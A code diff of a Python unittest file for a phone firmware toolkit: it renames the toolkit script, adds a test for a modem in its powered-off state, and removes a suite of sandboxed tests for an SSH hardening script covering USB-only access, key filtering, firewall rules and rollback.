-    script=(BASE/'bananarchy-toolkit.sh').read_text().split("modem_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
-    proc=self.p/'remoteproc'; modem=proc/'remoteproc0';modem.mkdir(parents=True);(modem/'name').write_text('modem\n');(modem/'state').write_text('running\n')
+    script=(BASE/'minibanana-toolkit.sh').read_text().split("modem_script(){ cat <<'SH'\n",1)[1].split('\nSH\n',1)[0]
+    proc=self.p/'remoteproc'; modem=proc/'remoteproc0';modem.mkdir(parents=True);(modem/'name').write_text('4080000.remoteproc\n');(modem/'state').write_text('running\n')
+    helper=self.bin/'minimal-modem';helper.write_text('#!/bin/sh\necho "${MODEM_POWER:-ON}"\n');helper.chmod(0o755)
     mm=self.bin/'mmcli';mm.write_text("""#!/bin/sh
 if [ "$1" = -i ]; then exit 0; fi
 printf '%s\n' "modem.generic.state : $MODEM_STATE" "modem.3gpp.registration-state : $REG_STATE" "modem.generic.sim : /org/freedesktop/ModemManager1/SIM/0" "modem.generic.unlock-required : none"
 """);mm.chmod(0o755)
+    r=subprocess.run(['sh','-c',script,'fixture',str(proc)],env={**self.env,'MODEM_POWER':'OFF'},capture_output=True,text=True);self.assertEqual(r.returncode,0,r.stdout);self.assertIn('intentionally OFF',r.stdout)
     for state,reg,rc in [('registered','home',0),('enabled','idle',2),('failed','unknown',1)]:
         r=subprocess.run(['sh','-c',script,'fixture',str(proc)],env={**self.env,'MODEM_STATE':state,'REG_STATE':reg},capture_output=True,text=True);self.assertEqual(r.returncode,rc,r.stdout+r.stderr)
     (modem/'state').write_text('crashed\n');r=subprocess.run(['sh','-c',script,'fixture',str(proc)],env={**self.env,'MODEM_STATE':'registered','REG_STATE':'home'},capture_output=True,text=True);self.assertEqual(r.returncode,1,r.stdout+r.stderr)
@@ -506,112 +465,6 @@ printf '%s\n' "modem.generic.state : $MODEM_STATE" "modem.3gpp.registration-stat
     work2=self.p/'resize2';work2.mkdir()
     r=subprocess.run([sys.executable,str(BASE/'rom_inspect.py'),'prepare',str(large),str(work2),str(304*M),original],env={**self.env,'MOCK_FORCE':'1'},stdout=subprocess.PIPE,stderr=subprocess.STDOUT,text=True,timeout=180)
     self.assertEqual(r.returncode,0,r.stdout); self.assertIn('tree comparison passed',r.stdout);self.assertIn('retrying forced resize',r.stdout);self.assertLessEqual((work2/'compact.img').stat().st_size,304*M);self.assertEqual(ri.digest(large),original)
-
-class SecurityPolicyTests(unittest.TestCase):
- """Execute phone policy functions in an isolated tree; no real root/network writes."""
- def setUp(self):
-    self.tmp=tempfile.TemporaryDirectory(); self.p=pathlib.Path(self.tmp.name); self.root=self.p/'phone'; self.root.mkdir(); self.bin=self.p/'bin';self.bin.mkdir()
-    self.back=self.root/'root/bananarchy-usb-ssh-backup';self.back.mkdir(parents=True)
-    for path in ('etc/ssh/sshd_config.d','etc/init.d','etc/conf.d','etc/skel/.ssh','root/.ssh','home/user/.ssh','proc/device-tree','etc/runlevels/default'):
-        (self.root/path).mkdir(parents=True,exist_ok=True)
-    self.env={**os.environ,'PATH':str(self.bin)+':'+os.environ['PATH'],'FIXROOT':str(self.root),'FIXBACK':str(self.back)}
-    self.script=(BASE/'security-hardening.sh').read_text().rsplit('main "$@"',1)[0]+'\nR=$FIXROOT\nBACK=$FIXBACK\n'
- def tearDown(self):self.tmp.cleanup()
- def stub(self,name,body):
-    p=self.bin/name;p.write_text('#!/bin/sh\n'+body+'\n');p.chmod(0o755)
- def runsh(self,body):
-    return subprocess.run(['sh','-c',self.script+body],env=self.env,capture_output=True,text=True,timeout=10)
- def test_usb_connection_and_serial_gate(self):
-    self.stub('ip',"case \"$*\" in *'addr show dev usb0'*) echo '2: usb0 inet 172.16.42.1/24';; *'route get 172.16.42.2'*) echo '172.16.42.2 dev usb0';; *) exit 1;; esac")
-    (self.root/'proc/device-tree/serial-number').write_bytes(b'BOOT123\x00')
-    (self.root/'proc/cmdline').write_text('quiet androidboot.serialno=BOOT123')
-    self.assertEqual(self.runsh("require_usb '172.16.42.2 40000 172.16.42.1 22' && require_serial BOOT123").returncode,0)
-    for addr in ('192.168.0.2 40000 172.16.42.1 22','172.16.42.2 40000 172.16.42.1 2222','172.16.42.2 40000 192.168.0.1 22'):
-        self.assertNotEqual(self.runsh("require_usb '"+addr+"'").returncode,0)
-    (self.root/'proc/cmdline').write_text('androidboot.serialno=OTHER')
-    self.assertNotEqual(self.runsh('require_serial BOOT123').returncode,0)
- def test_key_removal_preserves_other_keys_and_is_repeatable(self):
-    # Stub fingerprints, but execute the shipped filter against actual files.
-    self.stub('ssh-keygen',"case $(cat \"$2\") in *KNOWNKEY*) echo '256 SHA256:eVy/VhaTIcVRXWqCYFOSsXfBOBC+RW+WNafJfw/OZng (ED25519)';; *USERKEY*) echo '256 SHA256:other (ED25519)';; *) exit 1;; esac")
-    original='ssh-ed25519 USERKEY owner\nrestrict ssh-ed25519 KNOWNKEY changed-comment\n'
-    paths=[self.root/p for p in ('etc/skel/.ssh/authorized_keys','root/.ssh/authorized_keys','home/user/.ssh/authorized_keys')]
-    for p in paths:p.write_text(original);p.chmod(0o600)
-    r=self.runsh('filter_keys && keys_clean && filter_keys && keys_clean');self.assertEqual(r.returncode,0,r.stdout+r.stderr)
-    for p in paths:self.assertEqual(p.read_text(),'ssh-ed25519 USERKEY owner\n');self.assertEqual(p.stat().st_mode&0o777,0o600)
-    paths[0].write_text('ssh-ed25519 BADKEY invalid\n')
-    self.assertNotEqual(self.runsh('filter_keys').returncode,0)
-    self.assertEqual(paths[0].read_text(),'ssh-ed25519 BADKEY invalid\n')
- def test_firewall_and_listener_policy(self):
-    r=self.runsh('render_rules; render_drop; render_guard');self.assertEqual(r.returncode,0,r.stderr)
-    for line in ('tcp dport 2222 drop','meta nfproto ipv6 tcp dport 22 drop','tcp dport 22 iifname != "usb0" drop','ip daddr != 172.16.42.1 tcp dport 22 drop','ListenAddress 172.16.42.1','PermitRootLogin no','DisableForwarding yes','before sshd bananarchy-sshd-debug'):
-        self.assertIn(line,r.stdout)
-    self.stub('ss','echo "$LISTENERS"')
-    good='LISTEN 0 128 172.16.42.1:22 0.0.0.0:* users:(("sshd",pid=1,fd=3))'
-    self.env['LISTENERS']=good;self.assertEqual(self.runsh('check_listeners').returncode,0)
-    for extra in ('LISTEN 0 128 0.0.0.0:22 0.0.0.0:* users:(("sshd",pid=1))','LISTEN 0 128 [::]:22 [::]:* users:(("sshd",pid=1))','LISTEN 0 128 172.16.42.1:2222 0.0.0.0:* users:(("sshd",pid=1))'):
-        self.env['LISTENERS']=good+'\n'+extra;self.assertNotEqual(self.runsh('check_listeners').returncode,0)
- def test_backup_and_restore_original_files(self):
-    original=self.root/'etc/conf.d/sshd'; original.write_text('original\n');original.chmod(0o640)
-    key=self.root/'home/user/.ssh/authorized_keys';key.write_text('original key\n');key.chmod(0o600)
-    r=self.runsh('backup_files && printf new > "$R$CONF" && printf new > "$R/home/user/.ssh/authorized_keys" && render_drop | write_file "$DROP" 644 && restore_files');self.assertEqual(r.returncode,0,r.stdout+r.stderr)
-    self.assertEqual(original.read_text(),'original\n');self.assertEqual(original.stat().st_mode&0o777,0o640);self.assertEqual(key.read_text(),'original key\n')
-    self.assertFalse((self.root/'etc/ssh/sshd_config.d/00-bananarchy-usb-only.conf').exists())
- def test_commit_requires_changed_password_record(self):
-    shadow=self.root/'etc/shadow';shadow.write_text('user:old-fixture-hash:0:0:99999:7:::\n')
-    (self.back/'state').write_text('pending\n')
-    self.stub('passwd','exit 0')
-    r=self.runsh('verify_policy(){ return 0; }; commit_policy');self.assertNotEqual(r.returncode,0,r.stdout+r.stderr)
-    self.assertEqual((self.back/'state').read_text(),'pending\n')
-    self.stub('passwd', 'echo "user:new-fixture-hash:0:0:99999:7:::" > "$FIXROOT/etc/shadow"')
-    r=self.runsh('verify_policy(){ return 0; }; commit_policy');self.assertEqual(r.returncode,0,r.stdout+r.stderr)
-    self.assertEqual((self.back/'state').read_text(),'committed\n');self.assertNotIn('fixture-hash',r.stdout+r.stderr)
-    self.assertNotEqual(self.runsh('verify_policy(){ return 0; }; commit_policy').returncode,0)
- def test_pending_rollback_restores_config_and_stops_after_commit(self):
-    old=self.root/'etc/conf.d/sshd';old.write_text('original\n')
-    self.stub('rc-service','[ "$2" = start ]')
-    self.stub('nft','exit 1')
-    # Simulate daemon lifecycle; no actual process is signaled.
-    lifecycle='main_listener(){ echo "4242 /usr/sbin/sshd.pam"; }; reload_main(){ return 0; }; select_binary(){ return 0; }; validate_main(){ return 0; }; '
-    r=self.runsh(lifecycle+'backup_files && printf new > "$R$CONF" && set_state pending && rollback')
-    self.assertEqual(r.returncode,0,r.stdout+r.stderr);self.assertEqual(old.read_text(),'original\n');self.assertEqual((self.back/'state').read_text(),'rolledback\n')
-    r=self.runsh('printf committed > "$R$CONF" && set_state committed && rollback')
-    self.assertEqual(r.returncode,0,r.stdout+r.stderr);self.assertEqual(old.read_text(),'committed')
- def test_active_pam_daemon_selection_and_ambiguity(self):
-    self.stub('ss','printf "%s\\n" "$LISTENERS"')
-    (self.root/'usr/sbin').mkdir(parents=True)
-    for name in ('sshd','sshd.pam'):
-        f=self.root/'usr/sbin'/name;f.write_text('#!/bin/sh\nexit 0\n');f.chmod(0o755)
-    proc=self.root/'proc/4242';proc.mkdir();(proc/'exe').symlink_to('/usr/sbin/sshd.pam')
-    (self.root/'etc/ssh/sshd_config').write_text('UsePAM yes\n')
-    good='LISTEN 0 128 172.16.42.1:22 0.0.0.0:* users:(("sshd.pam",pid=4242,fd=3))'
-    self.env['LISTENERS']=good
-    r=self.runsh('select_binary && [ "$SSHD_BIN" = /usr/sbin/sshd.pam ] && validate_main');self.assertEqual(r.returncode,0,r.stdout+r.stderr)
-    self.assertEqual(self.runsh('check_listeners').returncode,0)
-    self.env['LISTENERS']=good+'\n'+good.replace('pid=4242','pid=4343')
-    self.assertNotEqual(self.runsh('select_binary').returncode,0)
-    self.env['LISTENERS']=good;(proc/'exe').unlink();(proc/'exe').symlink_to('/usr/sbin/sshd')
-    self.assertNotEqual(self.runsh('select_binary').returncode,0)
- def test_debug_listener_requires_owned_socket_and_config(self):
-    self.stub('ss','printf "%s\\n" "$LISTENERS"')
-    proc=self.root/'proc/4243';proc.mkdir();(proc/'exe').symlink_to('/usr/sbin/sshd.pam')
-    (proc/'cmdline').write_bytes(b'/usr/sbin/sshd.pam\x00-f\x00/etc/ssh/sshd_config_debug\x00')
-    good='LISTEN 0 128 172.16.42.1:2222 0.0.0.0:* users:(("sshd.pam",pid=4243,fd=3))'
-    self.env['LISTENERS']=good
-    r=self.runsh('debug_listener');self.assertEqual(r.returncode,0,r.stderr);self.assertEqual(r.stdout.strip(),'4243')
-    for listing in (good.replace('172.16.42.1','0.0.0.0'),good+'\n'+good.replace(':2222',':22'),good.replace('pid=4243','pid=1')):
-        self.env['LISTENERS']=listing;self.assertNotEqual(self.runsh('debug_listener').returncode,0)
-    self.env['LISTENERS']=good;(proc/'cmdline').write_bytes(b'/usr/sbin/sshd.pam\x00-f\x00/etc/ssh/sshd_config\x00')
-    self.assertNotEqual(self.runsh('debug_listener').returncode,0)
- def test_copy_preserved_existing_destination(self):
-    src=self.root/'etc/conf.d/sshd';dst=self.root/'etc/conf.d/copy'
-    src.write_text('original\n');src.chmod(0o640);dst.write_text('old\n');dst.chmod(0o600)
-    r=self.runsh('copy_preserved "$R/etc/conf.d/sshd" "$R/etc/conf.d/copy"');self.assertEqual(r.returncode,0,r.stdout+r.stderr)
-    self.assertEqual(dst.read_bytes(),src.read_bytes());self.assertEqual(dst.stat().st_mode&0o777,0o640)
-    self.assertEqual((dst.stat().st_uid,dst.stat().st_gid),(src.stat().st_uid,src.stat().st_gid))
- def test_unsafe_existing_symlink_rejected(self):
-    link=self.root/'etc/conf.d/sshd';link.symlink_to(self.p/'outside')
-    self.assertNotEqual(self.runsh('backup_files').returncode,0)
-    self.assertFalse((self.p/'outside').exists())
 
 class ArchiveTreeTests(unittest.TestCase):
  def setUp(self):
